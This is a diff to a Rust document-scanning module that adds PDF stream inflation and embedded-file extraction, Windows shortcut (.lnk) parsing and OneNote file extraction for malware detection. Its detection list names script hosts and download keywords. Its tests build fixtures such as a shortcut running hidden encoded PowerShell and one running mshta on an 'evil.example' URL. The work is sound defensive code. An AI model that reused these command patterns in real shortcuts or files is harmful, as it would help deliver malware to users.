@@ -83,8 +83,125 @@ fn pdf_scan(data: &[u8]) -> ([bool; 6], bool) {
     (seen, mz)
 }
 
-fn pdf(data: &[u8]) -> Vec<String> {
-    let ([open, aa, js1, js2, launch, embedded], mz) = pdf_scan(data);
+const PDF_BUDGET: usize = 32 << 20; // inflated streams + embedded files of one PDF (zip-bomb guard)
+
+pub fn is_pdf(data: &[u8]) -> bool {
+    data[..data.len().min(1024)].windows(5).any(|w| w == b"%PDF-")
+}
+
+/// What a PDF's streams hold: ordinary FlateDecode streams inflated and joined (object streams hide /JavaScript
+/// and /OpenAction there, and scripts live in them), and embedded files with their names.
+pub struct Pdf {
+    pub inflated: Vec<u8>,
+    pub files: Vec<(String, Vec<u8>)>,
+}
+
+fn find_at(hay: &[u8], needle: &[u8], from: usize) -> Option<usize> {
+    hay.get(from..)?.windows(needle.len()).position(|w| w == needle).map(|i| from + i)
+}
+
+/// Inflates a zlib stream, keeping what decoded before an error (malformed streams are common in malware).
+fn inflate(raw: &[u8], cap: usize) -> Vec<u8> {
+    use std::io::Read;
+    let (mut out, mut buf) = (vec![], [0u8; 16384]);
+    let mut d = flate2::read::ZlibDecoder::new(raw);
+    while out.len() < cap {
+        match d.read(&mut buf) {
+            Ok(0) | Err(_) => break,
+            Ok(n) => out.extend_from_slice(&buf[..n.min(cap - out.len())]),
+        }
+    }
+    out
+}
+
+fn number_after(data: &[u8], at: usize) -> Option<u32> {
+    let s: String = data.get(at..)?.iter().skip_while(|b| b.is_ascii_whitespace()).take_while(|b| b.is_ascii_digit()).map(|&b| b as char).collect();
+    s.parse().ok()
+}
+
+/// `/F` as a whole key (not /Filter, /FlateDecode, /Fit).
+fn key_f(data: &[u8], from: usize, to: usize) -> Option<usize> {
+    let mut i = from;
+    while let Some(at) = find_at(&data[..to.min(data.len())], b"/F", i) {
+        if !data.get(at + 2).is_some_and(|c| c.is_ascii_alphanumeric()) {
+            return Some(at + 2);
+        }
+        i = at + 2;
+    }
+    None
+}
+
+/// {object number of an embedded file stream: its file name}, from Filespecs `<</F(name) /EF<</F 12 0 R>>>>`.
+fn filespec_names(data: &[u8]) -> std::collections::HashMap<u32, String> {
+    let mut out = std::collections::HashMap::new();
+    let mut i = 0;
+    while let Some(ef) = find_at(data, b"/EF", i) {
+        i = ef + 3;
+        let Some(obj) = key_f(data, ef + 3, ef + 64).and_then(|f| number_after(data, f)) else { continue };
+        // the name sits in the same dictionary, usually before /EF
+        let from = ef.saturating_sub(512);
+        let name = key_f(data, from, ef).map(|f| f + data[f..].iter().take_while(|b| b.is_ascii_whitespace()).count())
+            .filter(|&f| data.get(f) == Some(&b'('))
+            .map(|f| data[f + 1..].iter().take_while(|&&b| b != b')').take(200).filter(|b| b.is_ascii_graphic() || **b == b' ').map(|&b| b as char).collect::<String>());
+        if let Some(n) = name.map(|n| n.rsplit(['/', '\\']).next().unwrap_or("").to_string()).filter(|n| !n.is_empty()) {
+            out.insert(obj, n);
+        }
+    }
+    out
+}
+
+pub fn pdf_parts(data: &[u8]) -> Pdf {
+    let mut pdf = Pdf { inflated: vec![], files: vec![] };
+    if !is_pdf(data) {
+        return pdf;
+    }
+    let names = filespec_names(data);
+    let (mut i, mut left, mut count) = (0, PDF_BUDGET, 0);
+    while let Some(s) = find_at(data, b"stream", i) {
+        i = s + 6;
+        let body = match &data[s + 6..] {
+            r if r.starts_with(b"\r\n") => s + 8,
+            r if r.starts_with(b"\n") || r.starts_with(b"\r") => s + 7,
+            _ => continue,
+        };
+        if s > 0 && data[s - 1].is_ascii_alphabetic() {
+            continue; // "endstream"
+        }
+        let end = find_at(data, b"endstream", body).unwrap_or(data.len());
+        let head = &data[s.saturating_sub(4096)..s];
+        // the stream's own dictionary: after its "obj" and after any earlier stream's body
+        let after_prev = head.windows(9).rposition(|w| w == b"endstream").map_or(0, |p| p + 9);
+        let obj_at = head.windows(3).rposition(|w| w == b"obj").unwrap_or(0).max(after_prev);
+        let dict = &head[obj_at..];
+        let obj = String::from_utf8_lossy(&head[obj_at.saturating_sub(24)..obj_at]).split_whitespace().rev().nth(1).and_then(|n| n.parse::<u32>().ok());
+        let has = |k: &[u8]| dict.windows(k.len()).any(|w| w == k);
+        let flate = has(b"/FlateDecode") || [b"/Fl ", b"/Fl/", b"/Fl]"].iter().any(|k| has(*k));
+        let raw = &data[body..end];
+        if has(b"/EmbeddedFile") {
+            let bytes = if flate { inflate(raw, left) } else { raw[..raw.len().min(left)].to_vec() };
+            left -= bytes.len();
+            let name = obj.and_then(|o| names.get(&o).cloned()).unwrap_or_else(|| format!("embedded{}.bin", pdf.files.len() + 1));
+            pdf.files.push((name, bytes));
+        } else if flate {
+            let bytes = inflate(raw, left);
+            left -= bytes.len();
+            pdf.inflated.extend(bytes);
+            pdf.inflated.push(b'\n');
+        }
+        i = end;
+        count += 1;
+        if left == 0 || count > 20000 {
+            break;
+        }
+    }
+    pdf
+}
+
+pub fn check_pdf(data: &[u8], parts: &Pdf) -> Vec<String> {
+    let (raw, mz) = pdf_scan(data);
+    let (inner, _) = pdf_scan(&parts.inflated);
+    let [open, aa, js1, js2, launch, embedded] = std::array::from_fn(|k| raw[k] || inner[k]);
+    let mz = mz || parts.files.iter().any(|f| f.1.starts_with(b"MZ"));
     let mut out = vec![];
     if (open || aa) && (js1 || js2) {
         out.push("Document: PDF runs JavaScript on open".into());
@@ -92,10 +209,121 @@ fn pdf(data: &[u8]) -> Vec<String> {
     if launch {
         out.push("Document: PDF launches a program".into());
     }
-    if embedded && (mz || names_program(data, false)) {
+    let named = parts.files.iter().any(|f| names_program(f.0.as_bytes(), false));
+    if embedded && (mz || named || names_program(data, false)) {
         out.push("Suspicious document: PDF carries a program".into());
     }
     out
+}
+
+// --- Windows shortcuts (.lnk) ------------------------------------------------------------
+
+const LNK: &[u8] = b"\x4c\0\0\0\x01\x14\x02\0\0\0\0\0\xc0\0\0\0\0\0\0\x46";
+const HOSTS: &[&str] = &["powershell", "pwsh", "cmd.exe", "mshta", "rundll32", "wscript", "cscript", "regsvr32", "certutil", "bitsadmin", "conhost"];
+
+/// (target, arguments) of a shortcut (MS-SHLLINK). The target text also holds the readable names of the ID
+/// list, the environment-variable block and LinkInfo's path, since malware uses whichever hides it best.
+pub fn lnk_command(data: &[u8]) -> Option<(String, String)> {
+    if !data.starts_with(LNK) {
+        return None;
+    }
+    let u16at = |o: usize| data.get(o..o + 2).map(|b| u16::from_le_bytes([b[0], b[1]]) as usize);
+    let u32at = |o: usize| data.get(o..o + 4).map(|b| u32::from_le_bytes(b.try_into().unwrap()) as usize);
+    let printable = |b: &[u8]| -> String { b.iter().filter(|&&c| c != 0).map(|&c| if c.is_ascii_graphic() || c == b' ' { c as char } else { ' ' }).collect() };
+    let flags = u32at(0x14)?;
+    let (mut p, mut target) = (0x4c, String::new());
+    if flags & 1 != 0 {
+        let n = u16at(p)?;
+        target += &printable(data.get(p + 2..p + 2 + n)?);
+        p += 2 + n;
+    }
+    if flags & 2 != 0 {
+        let n = u32at(p)?;
+        let info = data.get(p..p + n)?;
+        if let Some(base) = info.get(u32at(p + 0x10)?..) {
+            target += " ";
+            target += &printable(&base[..base.iter().position(|&b| b == 0).unwrap_or(base.len())]);
+        }
+        p += n;
+    }
+    let wide = flags & 0x80 != 0;
+    let mut args = String::new();
+    for bit in [0x4, 0x8, 0x10, 0x20, 0x40] {
+        if flags & bit == 0 {
+            continue;
+        }
+        let len = u16at(p)? * if wide { 2 } else { 1 };
+        let raw = data.get(p + 2..p + 2 + len)?;
+        let s = if wide { String::from_utf16_lossy(&raw.chunks_exact(2).map(|c| u16::from_le_bytes([c[0], c[1]])).collect::<Vec<_>>()) } else { printable(raw) };
+        match bit {
+            0x8 => target = format!("{target} {s}"),
+            0x20 => args = s,
+            _ => {}
+        }
+        p += 2 + len;
+    }
+    // EnvironmentVariableDataBlock (signature 0xA0000001): the target with %VARS%, ANSI then UTF-16
+    if let Some(e) = data.get(p..).and_then(|x| x.windows(4).position(|w| w == b"\x01\0\0\xa0")) {
+        target += " ";
+        target += &printable(data.get(p + e + 4..(p + e + 4 + 260).min(data.len())).unwrap_or(&[]));
+    }
+    Some((target, args))
+}
+
+fn lnk(data: &[u8]) -> Vec<String> {
+    let Some((target, args)) = lnk_command(data) else { return vec![] };
+    let (t, a) = (target.to_lowercase(), format!(" {}", args.to_lowercase()));
+    let mut out = vec![];
+    if let Some(host) = HOSTS.iter().find(|h| t.contains(*h) || a.trim_start().starts_with(*h)) {
+        let ps = host.starts_with('p');
+        let encoded = (ps && [" -enc", " -e ", " -ec "].iter().any(|k| a.contains(k))) || a.contains("-encodedcommand") || a.contains("frombase64");
+        let download = ["http://", "https://", "downloadstring", "downloadfile", "invoke-webrequest", "iwr ", "start-bitstransfer", "net.webclient", "\\\\"].iter().any(|k| a.contains(k));
+        if encoded || download {
+            out.push(format!("Shortcut: runs {host} with {} arguments", if encoded { "encoded" } else { "download" }));
+        } else if a.contains("hidden") || args.len() > 1024 {
+            out.push(format!("Suspicious shortcut: runs {host} {}", if a.contains("hidden") { "in a hidden window" } else { "with padded arguments" }));
+        }
+    }
+    out.extend(crate::script::check(format!("{target} {args}").as_bytes()));
+    out
+}
+
+// --- OneNote embedded files -----------------------------------------------------------------
+
+/// Embedded files of a OneNote section (FileDataStoreObject: GUID, u64 length, 12 bytes, data), named by what
+/// they hold so the matching checks run on them.
+fn onenote_files(data: &[u8]) -> Vec<(String, Vec<u8>)> {
+    let (mut out, mut from, mut left) = (vec![], 0, PDF_BUDGET);
+    while let Some(at) = find_at(data, ONE_FILE, from) {
+        from = at + 16;
+        let Some(len) = data.get(at + 16..at + 24).map(|b| u64::from_le_bytes(b.try_into().unwrap()) as usize) else { break };
+        let start = at + 36;
+        let body = data.get(start..start.saturating_add(len.min(left)).min(data.len())).unwrap_or(&[]);
+        if body.is_empty() {
+            continue;
+        }
+        let l = String::from_utf8_lossy(&body[..body.len().min(4096)]).to_lowercase();
+        let ext = if body.starts_with(b"MZ") { "exe" } else if body.starts_with(b"PK\x03\x04") { "zip" } else if body.starts_with(b"%PDF") { "pdf" }
+            else if l.contains("<hta:") || l.contains("<script") { "hta" } else if l.contains("@echo") || l.contains("cmd /c") { "bat" }
+            else if l.contains("createobject") || l.contains("wscript") { "vbs" } else { "bin" };
+        left -= body.len();
+        out.push((format!("embedded{}.{ext}", out.len() + 1), body.to_vec()));
+        if left == 0 {
+            break;
+        }
+    }
+    out
+}
+
+/// Files inside a PDF or OneNote document, scanned like archive members.
+pub fn embedded(data: &[u8]) -> Vec<(String, Vec<u8>)> {
+    if is_pdf(data) {
+        pdf_parts(data).files
+    } else if data.starts_with(ONENOTE) {
+        onenote_files(data)
+    } else {
+        vec![]
+    }
 }
 
 // --- Office macros -------------------------------------------------------------------
@@ -177,8 +405,10 @@ pub fn vba_autorun(data: &[u8]) -> bool {
 
 /// Findings for a document's bytes; picks the format by its magic, so a renamed file is still checked.
 pub fn check(data: &[u8]) -> Vec<String> {
-    if data[..data.len().min(1024)].windows(5).any(|w| w == b"%PDF-") {
-        pdf(data)
+    if is_pdf(data) {
+        check_pdf(data, &pdf_parts(data))
+    } else if data.starts_with(LNK) {
+        lnk(data)
     } else if data.starts_with(OLE) {
         if !has_vba(data) {
             vec![]
@@ -216,7 +446,7 @@ pub fn check(data: &[u8]) -> Vec<String> {
 }
 
 #[cfg(test)]
-mod tests {
+pub mod tests {
     use super::*;
 
     /// MS-OVBA container holding `text` as literals only (enough for tests; real files use copy tokens too).
@@ -299,5 +529,89 @@ mod tests {
         assert_eq!(check(&one(b"<html>", "Open.hta")), ["Document: OneNote with embedded program"]);
         assert!(check(&one(b"\x89PNG", "photo.png")).is_empty());
         assert!(check(&one(b"{}", "data.json")).is_empty());
+    }
+
+    pub fn zlib(data: &[u8]) -> Vec<u8> {
+        use std::io::Write;
+        let mut e = flate2::write::ZlibEncoder::new(vec![], flate2::Compression::default());
+        e.write_all(data).unwrap();
+        e.finish().unwrap()
+    }
+
+    pub fn flate_obj(n: u32, dict: &str, body: &[u8]) -> Vec<u8> {
+        let z = zlib(body);
+        let mut v = format!("{n} 0 obj\n<</Filter/FlateDecode{dict}/Length {}>>stream\r\n", z.len()).into_bytes();
+        v.extend(z);
+        v.extend(b"\r\nendstream\nendobj\n");
+        v
+    }
+
+    #[test]
+    fn pdf_names_inside_object_streams() {
+        let mut pdf = b"%PDF-1.7\n".to_vec();
+        pdf.extend(flate_obj(4, "/Type/ObjStm/N 2/First 8", b"1 0 2 20 <</OpenAction 2 0 R>> <</S/JavaScript/JS(app.alert(1))>>"));
+        assert_eq!(check(&pdf), ["Document: PDF runs JavaScript on open"]);
+    }
+
+    #[test]
+    fn pdf_embedded_files_are_extracted() {
+        let mut pdf = b"%PDF-1.7\n3 0 obj\n<</Type/Filespec/F(invoice.pdf.exe)/UF(invoice.pdf.exe)/EF<</F 5 0 R>>>>\nendobj\n".to_vec();
+        pdf.extend(flate_obj(5, "/Type/EmbeddedFile", b"MZ\x90\0payload"));
+        assert_eq!(embedded(&pdf), [("invoice.pdf.exe".to_string(), b"MZ\x90\0payload".to_vec())]);
+        assert_eq!(check(&pdf), ["Suspicious document: PDF carries a program"]);
+    }
+
+    #[test]
+    fn clean_pdf_stays_clean() {
+        // the usual shape: OpenAction to fit the first page, compressed page content and fonts
+        let mut pdf = b"%PDF-1.7\n1 0 obj\n<</Type/Catalog/Pages 2 0 R/OpenAction[3 0 R/Fit]>>\nendobj\n".to_vec();
+        pdf.extend(flate_obj(4, "", b"BT /F1 12 Tf 72 712 Td (Hello, world) Tj ET"));
+        pdf.extend(flate_obj(6, "/Type/ObjStm/N 1/First 4", b"7 0 <</Type/Font/Subtype/Type1/BaseFont/Helvetica>>"));
+        assert!(check(&pdf).is_empty());
+        assert!(embedded(&pdf).is_empty());
+        assert!(pdf_parts(&pdf).inflated.windows(5).any(|w| w == b"Hello"));
+    }
+
+    /// A shortcut with a relative path and arguments (MS-SHLLINK, Unicode strings).
+    pub fn lnk_file(target: &str, args: &str) -> Vec<u8> {
+        let mut v = LNK.to_vec();
+        v.extend(0x8u32.wrapping_add(0x20).wrapping_add(0x80).to_le_bytes()); // HasRelativePath | HasArguments | IsUnicode
+        v.resize(0x4c, 0);
+        for s in [target, args] {
+            let w: Vec<u16> = s.encode_utf16().collect();
+            v.extend((w.len() as u16).to_le_bytes());
+            v.extend(w.iter().flat_map(|c| c.to_le_bytes()));
+        }
+        v
+    }
+
+    #[test]
+    fn shortcut_running_encoded_powershell() {
+        let ps = "..\\..\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe";
+        let lnk = lnk_file(ps, "-w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA");
+        assert_eq!(lnk_command(&lnk).unwrap().1, "-w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA");
+        assert!(check(&lnk).contains(&"Shortcut: runs powershell with encoded arguments".to_string()));
+        let dl = lnk_file("C:\\Windows\\System32\\mshta.exe", "https://evil.example/a.hta");
+        assert!(check(&dl).contains(&"Shortcut: runs mshta with download arguments".to_string()));
+    }
+
+    #[test]
+    fn clean_shortcut_stays_clean() {
+        assert!(check(&lnk_file("..\\Program Files\\Mozilla Firefox\\firefox.exe", "-P default")).is_empty());
+        // admin shortcuts run cmd and PowerShell with plain arguments all the time
+        assert!(check(&lnk_file("C:\\Windows\\System32\\cmd.exe", "/k cd /d C:\\Tools")).is_empty());
+    }
+
+    #[test]
+    fn onenote_files_are_extracted() {
+        let mut one = ONENOTE.to_vec();
+        one.extend(vec![0; 100]);
+        let hta = b"<html><hta:application/><script>new ActiveXObject('WScript.Shell')</script>";
+        one.extend(ONE_FILE);
+        one.extend((hta.len() as u64).to_le_bytes());
+        one.extend([0; 12]);
+        one.extend(hta);
+        one.extend(vec![0; 50]);
+        assert_eq!(embedded(&one), [("embedded1.hta".to_string(), hta.to_vec())]);
     }
 }
